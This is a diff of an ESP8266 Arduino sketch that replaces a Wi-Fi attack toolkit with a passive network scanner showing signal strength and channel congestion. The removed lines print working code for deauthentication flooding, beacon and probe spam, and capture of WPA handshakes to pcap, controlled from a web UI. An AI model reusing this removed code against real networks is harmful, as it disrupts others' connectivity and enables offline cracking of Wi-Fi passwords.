@@ -1,428 +1,202 @@
 #include <ESP8266WiFi.h>
 #include <ESPAsyncWebServer.h>
 
-extern "C" {
-  #include "user_interface.h"
-}
-
 // ============ কনফিগ ============
-const char* AP_SSID = "AxionToolkit";
+const char* AP_SSID = "AxionScanner";
 const char* AP_PASS = "axion1234";
 
 AsyncWebServer server(80);
 
 // ============ স্টেট ============
-bool deauthActive  = false;
-bool beaconActive  = false;
-bool probeActive   = false;
-bool captureActive = false;
-bool haveTarget    = false;
+bool     scanning    = false;
+uint32_t scanCount   = 0;
+unsigned long lastScanStart = 0;
+const unsigned long RESCAN_MS = 15000;
 
-uint8_t targetBssid[6];
-uint8_t targetChannel = 1;
-
-uint32_t pktCount   = 0;
-uint32_t eapolCount = 0;
-bool eapolSeen[4]   = {false,false,false,false};
-
-unsigned long lastDeauth = 0;
-unsigned long lastBeacon = 0;
-unsigned long lastProbe  = 0;
-
-// ============ PCAP র‍্যাম বাফার ============
-#define PCAP_MAX 24576
-uint8_t* pcapBuf = nullptr;
-size_t   pcapLen = 0;
-
-// ============ POST body বাফার (String-এর বদলে) ============
-char   postBuf[512];
-size_t postPos = 0;
+// শেষ স্ক্যানের ফলাফল JSON আকারে ক্যাশ করা
+String lastScanJson = "{\"networks\":[],\"count\":0}";
 
 // ============ Embedded Web UI ============
-const char INDEX_HTML[] = R"rawliteral(
+const char INDEX_HTML[] PROGMEM = R"rawliteral(
 <!doctype html>
-<html><head><meta charset="utf-8"><title>AXION Toolkit</title>
+<html><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>AXION WiFi Scanner</title>
 <style>
  body{font-family:monospace;background:#0b0f14;color:#e6edf3;margin:20px}
- h1{color:#58a6ff}
+ h1{color:#58a6ff;font-size:22px}
+ h2{color:#58a6ff;font-size:16px;margin-top:26px}
  button{background:#21262d;color:#e6edf3;border:1px solid #30363d;padding:8px 14px;
         margin:3px;border-radius:6px;cursor:pointer;font-family:inherit}
  button:hover{background:#30363d}
- .ok{color:#3fb950}.warn{color:#d29922}
- table{width:100%;border-collapse:collapse;margin-top:10px}
- th,td{border:1px solid #30363d;padding:6px;font-size:13px;text-align:left}
- th{background:#161b22}
- #status{margin:14px 0;padding:10px;background:#010409;border:1px solid #30363d;
-         border-radius:6px;font-size:13px;white-space:pre-wrap}
-</style></head><body>
-<h1>AXION &middot; ESP8266 Toolkit</h1>
-<div>
- <button onclick="scan()">Scan APs</button>
- <button onclick="toggle('beacon',true)">Beacon ON</button>
- <button onclick="toggle('beacon',false)">Beacon OFF</button>
- <button onclick="toggle('probe',true)">Probe ON</button>
- <button onclick="toggle('probe',false)">Probe OFF</button>
- <button onclick="stopCapture()">Stop Capture</button>
- <button onclick="downloadPcap()">Download .pcap</button>
- <button onclick="clearPcap()">Clear File</button>
-</div>
-<table id="aps"><thead><tr>
- <th>SSID</th><th>BSSID</th><th>Ch</th><th>RSSI</th><th>Actions</th>
-</tr></thead><tbody></tbody></table>
-<div id="status">ready</div>
+ table{border-collapse:collapse;width:100%;margin-top:10px;font-size:13px}
+ th,td{border:1px solid #30363d;padding:6px 8px;text-align:left}
+ th{background:#161b22;color:#58a6ff}
+ .bar{display:inline-block;height:10px;background:#3fb950;vertical-align:middle}
+ .muted{color:#8b949e}
+ .chan{display:flex;gap:4px;align-items:flex-end;height:80px;margin-top:10px}
+ .col{flex:1;text-align:center}
+ .colbar{background:#1f6feb;margin:0 auto;width:70%}
+</style></head>
+<body>
+<h1>AXION WiFi Scanner</h1>
+<div class="muted" id="info">loading...</div>
+<button onclick="rescan()">Rescan now</button>
+<span class="muted" id="status"></span>
+
+<h2>Networks</h2>
+<table>
+<thead><tr><th>#</th><th>SSID</th><th>BSSID</th><th>Ch</th><th>RSSI</th><th>Signal</th><th>Security</th></tr></thead>
+<tbody id="rows"></tbody>
+</table>
+
+<h2>Channel congestion (APs per channel)</h2>
+<div class="chan" id="chan"></div>
+<div class="muted" id="best"></div>
+
 <script>
-async function scan(){
-  log('scanning...');
-  const r=await fetch('/api/scan'); const j=await r.json();
-  const tb=document.querySelector('#aps tbody'); tb.innerHTML='';
-  j.aps.forEach(a=>{
-    const tr=document.createElement('tr');
-    tr.innerHTML=`<td>${a.ssid||'(hidden)'}</td><td>${a.bssid}</td>
-      <td>${a.ch}</td><td>${a.rssi}</td>
-      <td>
-        <button onclick="startCapture('${a.bssid}',${a.ch})">Capture HS</button>
-        <button onclick="startDeauth('${a.bssid}',${a.ch})">Deauth</button>
-      </td>`;
-    tb.appendChild(tr);
-  });
-  log(`found ${j.aps.length} APs`);
+function bars(rssi){
+  let pct = Math.max(0, Math.min(100, 2*(rssi+100)));
+  return '<span class="bar" style="width:'+Math.round(pct*0.6)+'px"></span> '+pct+'%';
 }
-async function toggle(type,on){
-  await fetch('/api/toggle',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({type,on})});
-  log(`${type} ${on?'ON':'OFF'}`);
+async function load(){
+  try{
+    let r = await fetch('/scan'); let d = await r.json();
+    document.getElementById('info').textContent =
+      'APs found: '+d.count+' | scans done: '+d.scans+' | uptime: '+d.uptime+'s | free heap: '+d.heap+' B | clients: '+d.clients;
+    document.getElementById('status').textContent = d.scanning ? 'scanning...' : '';
+    let tb = document.getElementById('rows'); tb.innerHTML='';
+    d.networks.forEach((n,i)=>{
+      let tr=document.createElement('tr');
+      tr.innerHTML='<td>'+(i+1)+'</td><td>'+(n.ssid||'<i class="muted">(hidden)</i>')+'</td><td>'+n.bssid+
+        '</td><td>'+n.channel+'</td><td>'+n.rssi+' dBm</td><td>'+bars(n.rssi)+'</td><td>'+n.enc+'</td>';
+      tb.appendChild(tr);
+    });
+    // channel chart 1..13
+    let counts = new Array(14).fill(0);
+    d.networks.forEach(n=>{ if(n.channel>=1&&n.channel<=13) counts[n.channel]++; });
+    let max = Math.max(1,...counts.slice(1));
+    let ch = document.getElementById('chan'); ch.innerHTML='';
+    for(let c=1;c<=13;c++){
+      let div=document.createElement('div'); div.className='col';
+      div.innerHTML='<div>'+counts[c]+'</div><div class="colbar" style="height:'+
+        Math.round(counts[c]/max*50+2)+'px"></div><div class="muted">'+c+'</div>';
+      ch.appendChild(div);
+    }
+    let best=[1,6,11].sort((a,b)=>counts[a]-counts[b])[0];
+    document.getElementById('best').textContent =
+      'Least crowded of 1/6/11: channel '+best+' ('+counts[best]+' APs)';
+  }catch(e){}
 }
-async function startDeauth(bssid,ch){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:true,bssid,ch})});
-  await toggle('deauth',true);
-  log(`deauth -> ${bssid}`);
-}
-async function startCapture(bssid,ch){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:true,bssid,ch})});
-  log(`capture started on ${bssid} (ch ${ch})`);
-  poll();
-}
-async function stopCapture(){
-  await fetch('/api/capture',{method:'POST',
-    headers:{'Content-Type':'application/json'},
-    body:JSON.stringify({start:false})});
-  log('capture stopped');
-}
-async function downloadPcap(){ window.location='/api/download'; }
-async function clearPcap(){ await fetch('/api/clear',{method:'POST'}); log('cleared'); }
-let pollTimer=null;
-function poll(){
-  if(pollTimer) clearInterval(pollTimer);
-  pollTimer=setInterval(async ()=>{
-    try{
-      const r=await fetch('/api/status'); const s=await r.json();
-      document.getElementById('status').innerHTML=
-        `capture:${s.capture}  deauth:${s.deauth}  beacon:${s.beacon}  probe:${s.probe}\n`+
-        `packets:${s.packets}  EAPOL:${s.eapol}  bytes:${s.bytes}\n`+
-        `M1:${s.m1?'Y':'N'} M2:${s.m2?'Y':'N'} M3:${s.m3?'Y':'N'} M4:${s.m4?'Y':'N'}\n`+
-        `4-way: ${s.complete?'<span class="ok">COMPLETE</span>':'<span class="warn">waiting...</span>'}`;
-    }catch(e){}
-  },1500);
-}
-function log(m){
-  const el=document.getElementById('status');
-  el.innerHTML=`[${new Date().toLocaleTimeString()}] ${m}\n`+el.innerHTML;
-}
-</script></body></html>
+async function rescan(){ await fetch('/rescan'); load(); }
+load(); setInterval(load, 3000);
+</script>
+</body></html>
 )rawliteral";
 
-// ============ PCAP রাইট ============
-void writePcapHeader() {
-  if(!pcapBuf) return;
-  struct __attribute__((packed)) {
-    uint32_t magic, sigfigs, snaplen, network;
-    uint16_t major, minor;
-    int32_t  thiszone;
-  } hdr = {0xa1b2c3d4, 0, 65535, 105, 2, 4, 0};
-  memcpy(pcapBuf, &hdr, sizeof(hdr));
-  pcapLen = sizeof(hdr);
-}
-
-void writePcapPacket(const uint8_t* data, uint16_t len) {
-  if(!pcapBuf) return;
-  if(pcapLen + 16 + len > PCAP_MAX) return;
-  struct __attribute__((packed)) {
-    uint32_t ts_sec, ts_usec, incl_len, orig_len;
-  } rec;
-  uint32_t now = millis();
-  rec.ts_sec  = now / 1000;
-  rec.ts_usec = (now % 1000) * 1000;
-  rec.incl_len = rec.orig_len = len;
-  memcpy(pcapBuf + pcapLen, &rec, sizeof(rec));
-  pcapLen += sizeof(rec);
-  memcpy(pcapBuf + pcapLen, data, len);
-  pcapLen += len;
-  pktCount++;
-}
-
-// ============ EAPOL ============
-bool isEapol(const uint8_t* buf, uint16_t len, int* msgNum) {
-  uint16_t hdrLen = 24;
-  uint16_t fc = buf[0] | (buf[1] << 8);
-  uint8_t type    = (fc >> 2) & 0x3;
-  uint8_t subtype = (fc >> 4) & 0xF;
-  if(type != 2) return false;
-  if(subtype & 0x8) hdrLen += 2;
-  if(len < hdrLen + 12) return false;
-  const uint8_t* llc = buf + hdrLen;
-  if(!(llc[0]==0xAA && llc[1]==0xAA && llc[2]==0x03)) return false;
-  if(!(llc[6]==0x88 && llc[7]==0x8E)) return false;
-  const uint8_t* eapol = llc + 8;
-  if(eapol[1] != 0x03) return false;
-  const uint8_t* key = eapol + 4;
-  uint16_t ki = (key[1] << 8) | key[2];
-  bool ack     = ki & 0x0080;
-  bool mic     = ki & 0x0100;
-  bool secure  = ki & 0x0200;
-  bool install = ki & 0x0040;
-  if( ack && !mic)                            *msgNum = 1;
-  else if( ack &&  mic && !secure && !install) *msgNum = 2;
-  else if( ack &&  mic &&  secure)             *msgNum = 3;
-  else if(!ack &&  mic)                        *msgNum = 4;
-  else return false;
-  return true;
-}
-
-// ============ Sniffer ============
-void snifferCb(uint8_t* buf, uint16_t len) {
-  if(len < 24) return;
-  if(!captureActive || !haveTarget) return;
-  bool match = false;
-  for(int i=0;i<6;i++){
-    if((buf[10+i]==targetBssid[i]) || (buf[16+i]==targetBssid[i])) { match=true; break; }
+// ============ হেল্পার ============
+String encName(uint8_t enc) {
+  switch (enc) {
+    case ENC_TYPE_NONE: return "Open";
+    case ENC_TYPE_WEP:  return "WEP";
+    case ENC_TYPE_TKIP: return "WPA/TKIP";
+    case ENC_TYPE_CCMP: return "WPA2/CCMP";
+    case ENC_TYPE_AUTO: return "WPA/WPA2";
+    default:            return "Unknown";
   }
-  if(!match) return;
-  int msg = 0;
-  if(isEapol(buf, len, &msg)) { eapolSeen[msg-1] = true; eapolCount++; }
-  writePcapPacket(buf, len);
 }
 
-// ============ Attacks ============
-void sendDeauth(uint8_t* bssid) {
-  uint8_t pkt[26] = {
-    0xC0,0x00,0x00,0x00,
-    0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,
-    0,0,0,0,0,0, 0,0,0,0,0,0,
-    0x00,0x00, 0x07,0x00
-  };
-  memcpy(&pkt[10], bssid, 6);
-  memcpy(&pkt[16], bssid, 6);
-  wifi_send_pkt_freedom(pkt, 26, 0);
-}
-
-const char* spamSSIDs[] = {"FreeWiFi","Starbucks","Guest","Home","Airport","Public"};
-
-void sendBeacon(const char* ssid) {
-  uint8_t pkt[128]; memset(pkt, 0, sizeof(pkt));
-  uint8_t bc[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
-  pkt[0] = 0x80;
-  memcpy(&pkt[4],  bc, 6);
-  for(int i=0;i<6;i++) pkt[10+i] = random(256);
-  memcpy(&pkt[16], bc, 6);
-  int s = strlen(ssid); if(s > 32) s = 32;
-  pkt[36] = 0x00; pkt[37] = s;
-  memcpy(&pkt[38], ssid, s);
-  wifi_send_pkt_freedom(pkt, 38 + s, 0);
-}
-
-void sendProbe(const char* ssid) {
-  uint8_t pkt[128]; memset(pkt, 0, sizeof(pkt));
-  uint8_t bc[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
-  pkt[0] = 0x40;
-  memcpy(&pkt[4],  bc, 6);
-  for(int i=0;i<6;i++) pkt[10+i] = random(256);
-  memcpy(&pkt[16], bc, 6);
-  int s = strlen(ssid); if(s > 32) s = 32;
-  pkt[24] = 0x00; pkt[25] = s;
-  memcpy(&pkt[26], ssid, s);
-  wifi_send_pkt_freedom(pkt, 26 + s, 0);
-}
-
-// ============ JSON escape ============
-String jsonEscape(const String& s){
-  String o; o.reserve(s.length() + 4);
-  for(size_t i=0;i<s.length();i++){
+String jsonEscape(const String& s) {
+  String out;
+  for (size_t i = 0; i < s.length(); i++) {
     char c = s[i];
-    if(c=='"')       o += "\\\"";
-    else if(c=='\\') o += "\\\\";
-    else if(c=='\n') o += "\\n";
-    else if(c=='\r') o += "\\r";
-    else if(c=='\t') o += "\\t";
-    else if((uint8_t)c < 0x20) o += ' ';
-    else o += c;
+    if (c == '"' || c == '\\') { out += '\\'; out += c; }
+    else if ((uint8_t)c < 0x20) { /* skip control chars */ }
+    else out += c;
   }
-  return o;
+  return out;
 }
 
-// ============ POST body সংগ্রহ (String-এর বদলে char buffer) ============
-// ESP8266 core 2.5.0-এ String(const char*, size_t) নেই,
-// তাই ম্যানুয়াল বাফারে জমা করে শেষে String() বানাই।
-bool collectPostBody(uint8_t* data, size_t len, size_t index, size_t total) {
-  if(index == 0) postPos = 0;
-  if(postPos + len >= sizeof(postBuf)) {
-    // overflow — কেটে দিই
-    size_t room = sizeof(postBuf) - postPos - 1;
-    if(room > 0) { memcpy(postBuf + postPos, data, room); postPos += room; }
-  } else {
-    memcpy(postBuf + postPos, data, len);
-    postPos += len;
-  }
-  if(index + len < total) return false;   // আরও ডেটা আসবে
-  postBuf[postPos] = 0;
-  return true;                             // সম্পূর্ণ
+void startScan() {
+  if (scanning) return;
+  WiFi.scanDelete();
+  WiFi.scanNetworks(true /* async */, true /* show hidden */);
+  scanning = true;
+  lastScanStart = millis();
 }
 
-// ============ Web routes ============
-void setupWeb(){
-  server.on("/", HTTP_GET, [](AsyncWebServerRequest* r){
-    r->send(200, "text/html", INDEX_HTML);
-  });
+void collectScan() {
+  int n = WiFi.scanComplete();
+  if (n == WIFI_SCAN_RUNNING) return;
+  scanning = false;
+  if (n < 0) { n = 0; }
+  scanCount++;
 
-  server.on("/api/scan", HTTP_GET, [](AsyncWebServerRequest* r){
-    int n = WiFi.scanNetworks();
-    String json = "{\"aps\":[";
-    for(int i=0;i<n;i++){
-      if(i) json += ",";
-      json += "{\"ssid\":\""; json += jsonEscape(WiFi.SSID(i));
-      json += "\",\"bssid\":\""; json += WiFi.BSSIDstr(i);
-      json += "\",\"ch\":"; json += String(WiFi.channel(i));
-      json += ",\"rssi\":"; json += String(WiFi.RSSI(i));
-      json += "}";
-    }
-    json += "]}";
-    r->send(200, "application/json", json);
-  });
-
-  server.on("/api/capture", HTTP_POST,
-    [](AsyncWebServerRequest* r){}, NULL,
-    [](AsyncWebServerRequest* r, uint8_t* data, size_t len, size_t index, size_t total){
-      if(!collectPostBody(data, len, index, total)) return;
-
-      String body(postBuf);          // এখন নিরাপদে String()
-      bool start = body.indexOf("\"start\":true") >= 0;
-      if(start){
-        int p = body.indexOf("\"bssid\":\"");
-        unsigned int b[6] = {0,0,0,0,0,0};
-        if(p >= 0){
-          p += 9;
-          sscanf(body.c_str() + p, "%x:%x:%x:%x:%x:%x",
-                 &b[0],&b[1],&b[2],&b[3],&b[4],&b[5]);
-        }
-        for(int i=0;i<6;i++) targetBssid[i] = (uint8_t)b[i];
-
-        int cp = body.indexOf("\"ch\":");
-        int ch = (cp >= 0) ? atoi(body.c_str() + cp + 5) : 1;
-
-        targetChannel = (uint8_t)ch;
-        haveTarget    = true;
-        wifi_set_channel(ch);
-
-        if(!pcapBuf) pcapBuf = (uint8_t*)malloc(PCAP_MAX);
-        writePcapHeader();
-        captureActive = true;
-        memset(eapolSeen, 0, sizeof(eapolSeen));
-      } else {
-        captureActive = false;
+  // RSSI অনুযায়ী সাজানো (শক্তিশালী আগে) — simple selection sort on indices
+  int idx[64];
+  int m = n > 64 ? 64 : n;
+  for (int i = 0; i < m; i++) idx[i] = i;
+  for (int i = 0; i < m; i++)
+    for (int j = i + 1; j < m; j++)
+      if (WiFi.RSSI(idx[j]) > WiFi.RSSI(idx[i])) {
+        int t = idx[i]; idx[i] = idx[j]; idx[j] = t;
       }
-      r->send(200, "application/json", "{\"ok\":true}");
-    });
 
-  server.on("/api/toggle", HTTP_POST,
-    [](AsyncWebServerRequest* r){}, NULL,
-    [](AsyncWebServerRequest* r, uint8_t* data, size_t len, size_t index, size_t total){
-      if(!collectPostBody(data, len, index, total)) return;
+  String json = "{\"count\":";
+  json += m;
+  json += ",\"networks\":[";
+  for (int i = 0; i < m; i++) {
+    int k = idx[i];
+    if (i) json += ",";
+    json += "{\"ssid\":\"" + jsonEscape(WiFi.SSID(k)) + "\"";
+    json += ",\"bssid\":\"" + WiFi.BSSIDstr(k) + "\"";
+    json += ",\"channel\":" + String(WiFi.channel(k));
+    json += ",\"rssi\":" + String(WiFi.RSSI(k));
+    json += ",\"enc\":\"" + encName(WiFi.encryptionType(k)) + "\"}";
+  }
+  json += "]}";
+  lastScanJson = json;
+  WiFi.scanDelete();
+}
 
-      String body(postBuf);
-      bool on = body.indexOf("\"on\":true") >= 0;
-      if(body.indexOf("\"type\":\"deauth\"") >= 0) deauthActive = on;
-      else if(body.indexOf("\"type\":\"beacon\"") >= 0) beaconActive = on;
-      else if(body.indexOf("\"type\":\"probe\"") >= 0) probeActive = on;
-      r->send(200, "application/json", "{\"ok\":true}");
-    });
+// ============ সেটআপ ============
+void setup() {
+  Serial.begin(115200);
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAP(AP_SSID, AP_PASS);
+  Serial.print("AP IP: ");
+  Serial.println(WiFi.softAPIP());
 
-  server.on("/api/status", HTTP_GET, [](AsyncWebServerRequest* r){
-    String j = "{";
-    j += "\"deauth\":";  j += deauthActive  ? "true" : "false";
-    j += ",\"beacon\":"; j += beaconActive  ? "true" : "false";
-    j += ",\"probe\":";  j += probeActive   ? "true" : "false";
-    j += ",\"capture\":";j += captureActive ? "true" : "false";
-    j += ",\"packets\":";j += String(pktCount);
-    j += ",\"eapol\":";  j += String(eapolCount);
-    j += ",\"m1\":";     j += eapolSeen[0] ? "true" : "false";
-    j += ",\"m2\":";     j += eapolSeen[1] ? "true" : "false";
-    j += ",\"m3\":";     j += eapolSeen[2] ? "true" : "false";
-    j += ",\"m4\":";     j += eapolSeen[3] ? "true" : "false";
-    j += ",\"complete\":"; j += (eapolSeen[1] && eapolSeen[2]) ? "true" : "false";
-    j += ",\"bytes\":";  j += String((unsigned)pcapLen);
-    j += "}";
-    r->send(200, "application/json", j);
+  server.on("/", HTTP_GET, [](AsyncWebServerRequest* req) {
+    req->send_P(200, "text/html", INDEX_HTML);
   });
 
-  server.on("/api/download", HTTP_GET, [](AsyncWebServerRequest* r){
-    if(!pcapBuf || pcapLen == 0){
-      r->send(404, "text/plain", "no capture");
-      return;
-    }
-    AsyncWebServerResponse* resp = r->beginResponse(
-      "application/vnd.tcpdump.pcap", pcapLen,
-      [](uint8_t* buffer, unsigned int maxLen, unsigned int index) -> unsigned int {
-        if(index >= pcapLen) return 0;
-        size_t remaining = pcapLen - index;
-        size_t toSend = (remaining < maxLen) ? remaining : maxLen;
-        memcpy(buffer, pcapBuf + index, toSend);
-        return (unsigned int)toSend;
-      });
-    resp->addHeader("Content-Disposition", "attachment; filename=\"capture.pcap\"");
-    r->send(resp);
+  server.on("/scan", HTTP_GET, [](AsyncWebServerRequest* req) {
+    // ক্যাশ করা ফলাফলের সাথে লাইভ স্ট্যাটাস জুড়ে দেওয়া
+    String body = lastScanJson;
+    body.remove(body.length() - 1);  // শেষের } বাদ
+    body += ",\"scans\":" + String(scanCount);
+    body += ",\"scanning\":" + String(scanning ? "true" : "false");
+    body += ",\"uptime\":" + String(millis() / 1000);
+    body += ",\"heap\":" + String(ESP.getFreeHeap());
+    body += ",\"clients\":" + String(WiFi.softAPgetStationNum());
+    body += "}";
+    req->send(200, "application/json", body);
   });
 
-  server.on("/api/clear", HTTP_POST, [](AsyncWebServerRequest* r){
-    pcapLen    = 0;
-    pktCount   = 0;
-    eapolCount = 0;
-    memset(eapolSeen, 0, sizeof(eapolSeen));
-    r->send(200, "application/json", "{\"ok\":true}");
+  server.on("/rescan", HTTP_GET, [](AsyncWebServerRequest* req) {
+    startScan();
+    req->send(200, "text/plain", "ok");
   });
 
   server.begin();
+  startScan();
 }
 
-// ============ setup / loop ============
-void setup(){
-  Serial.begin(115200);
-
-  WiFi.mode(WIFI_AP_STA);
-  WiFi.softAP(AP_SSID, AP_PASS);
-  delay(300);
-
-  wifi_set_channel(1);
-  wifi_set_promiscuous_rx_cb(snifferCb);
-  wifi_promiscuous_enable(1);
-
-  setupWeb();
-  Serial.println("AP up: http://192.168.4.1");
-}
-
-void loop(){
-  unsigned long now = millis();
-  if(deauthActive && haveTarget && now - lastDeauth > 2000){
-    sendDeauth(targetBssid); lastDeauth = now;
-  }
-  if(beaconActive && now - lastBeacon > 500){
-    sendBeacon(spamSSIDs[random(6)]); lastBeacon = now;
-  }
-  if(probeActive && now - lastProbe > 200){
-    sendProbe(spamSSIDs[random(6)]); lastProbe = now;
+void loop() {
+  if (scanning) {
+    collectScan();
+  } else if (millis() - lastScanStart > RESCAN_MS) {
+    startScan();
   }
   delay(10);
 }
